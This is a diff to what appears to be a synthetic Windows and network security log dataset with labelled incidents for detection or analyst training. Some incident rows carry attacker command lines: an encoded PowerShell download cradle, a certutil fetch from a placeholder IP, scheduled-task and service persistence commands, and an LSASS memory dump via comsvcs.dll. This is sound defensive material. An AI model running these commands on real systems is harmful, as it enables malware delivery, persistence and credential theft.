@@ -8,10 +8,165 @@ _time,sourcetype,event_type,host,user,src_ip,dest_ip,action,event_id,process_nam
 2026-11-18T09:11:00,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
 2026-11-18T09:11:15,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
 2026-11-18T09:11:30,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
-2026-11-18T09:11:45,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
+2026-11-18T09:12:00,WinEventLog:Security,logon,srv-file-01,j.smith,10.20.8.31,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
 2026-11-18T09:12:00,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
 2026-11-18T09:12:15,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
 2026-11-18T09:12:30,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
-2026-11-18T09:12:45,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
 2026-11-18T09:13:00,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
-2026-11-18T09:15:00,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,success,4624,,,,,,0,critical,high,IT,INC-1001,Success follows repeated failures; validate account owner and source
+2026-11-18T09:13:15,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
+2026-11-18T09:13:30,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,failure,4625,,,,,,0,high,high,IT,INC-1001,Repeated failed logons from one external source
+2026-11-18T09:16:00,WinEventLog:Security,logon,srv-app-02,j.smith,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T09:20:00,WinEventLog:Security,logon,ws-fin-014,a.chen,10.20.4.25,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T09:24:00,WinEventLog:Security,logon,srv-file-01,t.jones,10.20.4.25,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T09:24:00,WinEventLog:Security,authentication,srv-app-02,administrator,198.51.100.77,srv-app-02,success,4624,,,,,,0,critical,high,IT,INC-1001,Success follows repeated failures; validate account owner and source
+2026-11-18T09:28:00,WinEventLog:Security,logon,srv-file-01,a.chen,10.20.8.31,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T09:32:00,WinEventLog:Security,logon,srv-file-01,svc_backup,10.20.4.25,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T09:36:00,WinEventLog:Security,logon,srv-app-02,t.jones,10.20.6.18,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T09:40:00,WinEventLog:Security,logon,ws-fin-014,a.chen,10.20.8.31,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T09:41:00,WinEventLog:Security,group_change,srv-app-02,administrator,10.20.1.55,srv-app-02,added,4728,,,,,,0,high,high,IT,INC-1002,User added to privileged group
+2026-11-18T09:44:00,WinEventLog:Security,logon,srv-app-02,m.garcia,10.20.6.18,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T09:48:00,WinEventLog:Security,logon,ws-hr-006,a.chen,10.20.6.18,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T09:52:00,WinEventLog:Security,logon,ws-fin-014,j.smith,10.20.6.18,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T09:56:00,WinEventLog:Security,logon,ws-fin-014,m.garcia,10.20.6.18,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T10:00:00,WinEventLog:Security,logon,srv-file-01,m.garcia,10.20.4.25,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T10:02:00,WinEventLog:Security,account_create,srv-file-01,administrator,10.20.1.55,srv-file-01,created,4720,,,,,,0,high,high,IT,INC-1003,New account creation outside approved change window
+2026-11-18T10:04:00,WinEventLog:Security,logon,srv-app-02,t.jones,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T10:08:00,WinEventLog:Security,logon,srv-app-02,j.smith,10.20.8.31,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T10:12:00,WinEventLog:Security,logon,ws-sales-021,t.jones,10.20.6.18,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T10:16:00,WinEventLog:Security,logon,srv-file-01,a.chen,10.20.8.31,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T10:18:00,XmlWinEventLog:Microsoft-Windows-Sysmon/Operational,process,ws-fin-014,j.smith,10.20.4.25,ws-fin-014,executed,1,powershell.exe,winword.exe,powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA,,,0,high,high,Finance,INC-1004,Office process spawned encoded PowerShell
+2026-11-18T10:20:00,WinEventLog:Security,logon,ws-fin-014,j.smith,10.20.8.31,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T10:24:00,WinEventLog:Security,logon,ws-hr-006,m.garcia,10.20.4.25,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T10:28:00,WinEventLog:Security,logon,ws-hr-006,j.smith,10.20.6.18,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T10:32:00,WinEventLog:Security,logon,ws-sales-021,svc_backup,10.20.8.31,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T10:33:00,XmlWinEventLog:Microsoft-Windows-Sysmon/Operational,process,ws-sales-021,m.garcia,10.20.8.31,ws-sales-021,executed,1,certutil.exe,cmd.exe,certutil.exe -urlcache -split -f hxxp://203.0.113.50/update.bin C:\ProgramData\update.bin,,,0,high,medium,Sales,INC-1005,Certutil used with URL cache and remote file retrieval flags
+2026-11-18T10:36:00,WinEventLog:Security,logon,ws-sales-021,a.chen,10.20.6.18,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T10:40:00,WinEventLog:Security,logon,ws-sales-021,a.chen,10.20.8.31,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T10:44:00,WinEventLog:Security,logon,ws-sales-021,j.smith,10.20.8.31,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T10:48:00,WinEventLog:Security,logon,ws-hr-006,t.jones,10.20.8.31,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T10:51:00,WinEventLog:System,service_task,srv-app-02,administrator,10.20.1.55,srv-app-02,created,4698,schtasks.exe,cmd.exe,schtasks /create /tn \Microsoft\UpdateCheck /tr C:\ProgramData\updater.exe /sc minute /mo 30,,,0,high,high,IT,INC-1006,New scheduled task with unusual executable path
+2026-11-18T10:52:00,WinEventLog:Security,logon,ws-hr-006,a.chen,10.20.6.18,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T10:56:00,WinEventLog:Security,logon,srv-app-02,m.garcia,10.20.8.31,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T11:00:00,WinEventLog:Security,logon,srv-file-01,a.chen,10.20.8.31,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T11:04:00,WinEventLog:Security,logon,ws-sales-021,j.smith,10.20.4.25,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T11:07:00,WinEventLog:System,service_install,srv-file-01,administrator,10.20.1.55,srv-file-01,installed,7045,sc.exe,services.exe,sc create WinTelemetry binPath= C:\ProgramData\wtelemetry.exe start= auto,,,0,high,high,IT,INC-1007,New service installed from ProgramData
+2026-11-18T11:08:00,WinEventLog:Security,logon,ws-fin-014,m.garcia,10.20.6.18,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T11:12:00,WinEventLog:Security,logon,ws-sales-021,j.smith,10.20.4.25,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T11:16:00,WinEventLog:Security,logon,srv-file-01,m.garcia,10.20.4.25,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T11:20:00,WinEventLog:Security,logon,srv-app-02,svc_backup,10.20.8.31,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T11:22:00,XmlWinEventLog:Microsoft-Windows-Sysmon/Operational,process_access,ws-fin-014,j.smith,10.20.4.25,ws-fin-014,accessed,10,rundll32.exe,explorer.exe,"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 692 C:\ProgramData\lsass.dmp full",,,0,critical,high,Finance,INC-1008,Process command line indicates possible LSASS dump technique
+2026-11-18T11:24:00,WinEventLog:Security,logon,srv-app-02,a.chen,10.20.6.18,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T11:28:00,WinEventLog:Security,logon,ws-hr-006,a.chen,10.20.8.31,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T11:32:00,WinEventLog:Security,logon,srv-file-01,t.jones,10.20.6.18,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T11:35:00,stream:dns,dns,ws-sales-021,m.garcia,10.20.8.31,8.8.8.8,query,,,,,cdn-sync-update.example,,0,medium,medium,Sales,INC-1009,Low-prevalence domain queried repeatedly
+2026-11-18T11:36:00,WinEventLog:Security,logon,srv-file-01,svc_backup,10.20.8.31,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T11:36:00,stream:dns,dns,ws-sales-021,m.garcia,10.20.8.31,8.8.8.8,query,,,,,cdn-sync-update.example,,0,medium,medium,Sales,INC-1009,Low-prevalence domain queried repeatedly
+2026-11-18T11:37:00,stream:dns,dns,ws-sales-021,m.garcia,10.20.8.31,8.8.8.8,query,,,,,cdn-sync-update.example,,0,medium,medium,Sales,INC-1009,Low-prevalence domain queried repeatedly
+2026-11-18T11:38:00,stream:dns,dns,ws-sales-021,m.garcia,10.20.8.31,8.8.8.8,query,,,,,cdn-sync-update.example,,0,medium,medium,Sales,INC-1009,Low-prevalence domain queried repeatedly
+2026-11-18T11:39:00,stream:dns,dns,ws-sales-021,m.garcia,10.20.8.31,8.8.8.8,query,,,,,cdn-sync-update.example,,0,medium,medium,Sales,INC-1009,Low-prevalence domain queried repeatedly
+2026-11-18T11:40:00,WinEventLog:Security,logon,srv-app-02,m.garcia,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T11:44:00,WinEventLog:Security,logon,ws-hr-006,t.jones,10.20.6.18,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T11:48:00,WinEventLog:Security,logon,ws-fin-014,j.smith,10.20.4.25,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T11:52:00,WinEventLog:Security,logon,ws-hr-006,a.chen,10.20.8.31,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T11:56:00,WinEventLog:Security,logon,srv-app-02,t.jones,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T12:00:00,WinEventLog:Security,logon,srv-app-02,svc_backup,10.20.8.31,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T12:04:00,WinEventLog:Security,logon,srv-app-02,t.jones,10.20.6.18,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T12:04:00,stream:network_traffic,network,srv-file-01,svc_backup,10.20.1.20,203.0.113.80,allowed,,,,,,,850000000,high,high,IT,INC-1010,Large outbound transfer; compare with approved backup window
+2026-11-18T12:08:00,WinEventLog:Security,logon,srv-file-01,j.smith,10.20.8.31,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T12:10:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.100,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:11:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.101,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:12:00,WinEventLog:Security,logon,ws-fin-014,t.jones,10.20.6.18,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T12:12:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.102,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:13:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.103,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:14:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.104,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:15:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.105,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:16:00,WinEventLog:Security,logon,ws-sales-021,j.smith,10.20.6.18,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T12:16:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.106,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:17:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.107,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:18:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.108,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:19:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.109,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:20:00,WinEventLog:Security,logon,srv-app-02,a.chen,10.20.6.18,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T12:20:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.110,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:21:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.111,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:22:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.112,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:23:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.113,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:24:00,WinEventLog:Security,logon,ws-fin-014,m.garcia,10.20.8.31,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T12:24:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.114,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:25:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.115,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:26:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.116,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:27:00,stream:network_traffic,network,scanner-01,svc_vulnscan,10.20.1.90,10.20.1.117,allowed,,,,,,,0,medium,low,IT,TUNE-01,Approved vulnerability scanner sweep; known scanner source
+2026-11-18T12:28:00,WinEventLog:Security,logon,ws-hr-006,t.jones,10.20.4.25,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T12:32:00,WinEventLog:Security,logon,ws-sales-021,t.jones,10.20.8.31,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T12:36:00,WinEventLog:Security,logon,ws-hr-006,a.chen,10.20.6.18,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T12:40:00,WinEventLog:Security,logon,ws-hr-006,t.jones,10.20.8.31,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T12:44:00,WinEventLog:Security,logon,ws-fin-014,t.jones,10.20.6.18,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T12:44:00,mail:gateway,email,mail-gw-01,a.chen,198.51.100.91,10.20.6.18,delivered,,,,,,hxxps://login-m365-verify.example,0,high,medium,HR,INC-1011,Credential lure with lookalike sign-in URL
+2026-11-18T12:48:00,WinEventLog:Security,logon,srv-app-02,j.smith,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T12:48:00,WinEventLog:Security,authentication,ws-hr-006,a.chen,198.51.100.91,ws-hr-006,success,4624,,,,,,0,high,medium,HR,INC-1011,Authentication shortly after reported phishing delivery
+2026-11-18T12:52:00,WinEventLog:Security,logon,ws-sales-021,m.garcia,10.20.4.25,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T12:56:00,WinEventLog:Security,logon,ws-fin-014,a.chen,10.20.8.31,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T13:00:00,WinEventLog:Security,logon,ws-fin-014,j.smith,10.20.8.31,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T13:04:00,WinEventLog:Security,logon,srv-app-02,j.smith,10.20.8.31,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T13:05:00,WinEventLog:Security,authentication,srv-app-02,administrator,10.20.1.55,srv-app-02,success,4624,,,,,,0,high,high,IT,INC-1012,RDP logon from same source across multiple hosts
+2026-11-18T13:07:00,WinEventLog:Security,authentication,srv-file-01,administrator,10.20.1.55,srv-file-01,success,4624,,,,,,0,high,high,IT,INC-1012,RDP logon from same source across multiple hosts
+2026-11-18T13:08:00,WinEventLog:Security,logon,ws-hr-006,a.chen,10.20.8.31,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T13:09:00,WinEventLog:Security,authentication,ws-fin-014,administrator,10.20.1.55,ws-fin-014,success,4624,,,,,,0,high,high,Finance,INC-1012,RDP logon from same source across multiple hosts
+2026-11-18T13:12:00,WinEventLog:Security,logon,srv-app-02,t.jones,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T13:16:00,WinEventLog:Security,logon,ws-sales-021,t.jones,10.20.8.31,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T13:20:00,WinEventLog:Security,logon,srv-app-02,a.chen,10.20.8.31,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T13:24:00,WinEventLog:Security,logon,ws-hr-006,m.garcia,10.20.6.18,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T13:28:00,WinEventLog:Security,logon,ws-sales-021,svc_backup,10.20.8.31,ws-sales-021,success,4624,,,,,,0,informational,medium,Sales,,Routine interactive or service logon
+2026-11-18T13:32:00,WinEventLog:Security,logon,srv-app-02,j.smith,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T13:32:00,WinEventLog:Security,log_clear,srv-app-02,administrator,10.20.1.55,srv-app-02,cleared,1102,,,,,,0,critical,high,IT,INC-1013,Security audit log cleared
+2026-11-18T13:36:00,WinEventLog:Security,logon,ws-hr-006,j.smith,10.20.6.18,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T13:40:00,WinEventLog:Security,logon,ws-fin-014,t.jones,10.20.8.31,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T13:44:00,WinEventLog:Security,logon,ws-hr-006,t.jones,10.20.4.25,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T13:48:00,WinEventLog:Security,logon,ws-fin-014,j.smith,10.20.8.31,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T13:52:00,WinEventLog:Security,logon,ws-fin-014,a.chen,10.20.4.25,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T13:56:00,WinEventLog:Security,logon,ws-fin-014,m.garcia,10.20.4.25,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T14:00:00,WinEventLog:Security,logon,srv-file-01,a.chen,10.20.6.18,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:00:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.10,allowed,,,,,,,44597,informational,low,Finance,,Routine business network activity
+2026-11-18T14:03:00,stream:network_traffic,network,ws-hr-006,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,127185,informational,low,Finance,,Routine business network activity
+2026-11-18T14:04:00,WinEventLog:Security,logon,srv-app-02,a.chen,10.20.8.31,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:05:00,XmlWinEventLog:Microsoft-Windows-Sysmon/Operational,process,srv-app-02,svc_patch,10.20.1.12,srv-app-02,executed,1,powershell.exe,services.exe,powershell.exe -NoProfile -File C:\IT\ApprovedPatch\health-check.ps1,,,0,low,high,IT,TUNE-02,Approved signed maintenance script from managed patch host
+2026-11-18T14:06:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,16370,informational,low,Finance,,Routine business network activity
+2026-11-18T14:08:00,WinEventLog:Security,logon,ws-hr-006,t.jones,10.20.8.31,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T14:09:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,1565,informational,low,Finance,,Routine business network activity
+2026-11-18T14:12:00,WinEventLog:Security,logon,srv-app-02,a.chen,10.20.6.18,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:12:00,stream:network_traffic,network,ws-hr-006,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,120277,informational,low,Finance,,Routine business network activity
+2026-11-18T14:15:00,stream:network_traffic,network,ws-hr-006,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,146691,informational,low,Finance,,Routine business network activity
+2026-11-18T14:16:00,WinEventLog:Security,logon,srv-app-02,a.chen,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:18:00,stream:network_traffic,network,ws-sales-021,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,128577,informational,low,Finance,,Routine business network activity
+2026-11-18T14:20:00,WinEventLog:Security,logon,ws-fin-014,svc_backup,10.20.6.18,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T14:21:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.10,allowed,,,,,,,78780,informational,low,Finance,,Routine business network activity
+2026-11-18T14:24:00,WinEventLog:Security,logon,srv-app-02,svc_backup,10.20.6.18,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:24:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.10,allowed,,,,,,,143133,informational,low,Finance,,Routine business network activity
+2026-11-18T14:27:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,83209,informational,low,Finance,,Routine business network activity
+2026-11-18T14:28:00,WinEventLog:Security,logon,ws-fin-014,j.smith,10.20.4.25,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T14:30:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.10,allowed,,,,,,,125987,informational,low,Finance,,Routine business network activity
+2026-11-18T14:32:00,WinEventLog:Security,logon,srv-app-02,m.garcia,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:33:00,stream:network_traffic,network,ws-sales-021,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,42270,informational,low,Finance,,Routine business network activity
+2026-11-18T14:36:00,WinEventLog:Security,logon,ws-hr-006,a.chen,10.20.4.25,ws-hr-006,success,4624,,,,,,0,informational,medium,HR,,Routine interactive or service logon
+2026-11-18T14:36:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,22000,informational,low,Finance,,Routine business network activity
+2026-11-18T14:39:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.10,allowed,,,,,,,18815,informational,low,Finance,,Routine business network activity
+2026-11-18T14:40:00,WinEventLog:Security,logon,srv-file-01,svc_backup,10.20.4.25,srv-file-01,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:42:00,stream:network_traffic,network,ws-sales-021,j.smith,10.20.4.25,10.20.1.10,allowed,,,,,,,106847,informational,low,Finance,,Routine business network activity
+2026-11-18T14:44:00,WinEventLog:Security,logon,srv-app-02,a.chen,10.20.6.18,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:48:00,WinEventLog:Security,logon,srv-app-02,a.chen,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:52:00,WinEventLog:Security,logon,srv-app-02,t.jones,10.20.4.25,srv-app-02,success,4624,,,,,,0,informational,medium,IT,,Routine interactive or service logon
+2026-11-18T14:56:00,WinEventLog:Security,logon,ws-fin-014,t.jones,10.20.4.25,ws-fin-014,success,4624,,,,,,0,informational,medium,Finance,,Routine interactive or service logon
+2026-11-18T15:00:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,65543,informational,low,Finance,,Routine business network activity
+2026-11-18T15:03:00,stream:network_traffic,network,ws-sales-021,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,11418,informational,low,Finance,,Routine business network activity
+2026-11-18T15:06:00,stream:network_traffic,network,ws-sales-021,j.smith,10.20.4.25,10.20.1.10,allowed,,,,,,,110897,informational,low,Finance,,Routine business network activity
+2026-11-18T15:09:00,stream:network_traffic,network,ws-sales-021,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,149170,informational,low,Finance,,Routine business network activity
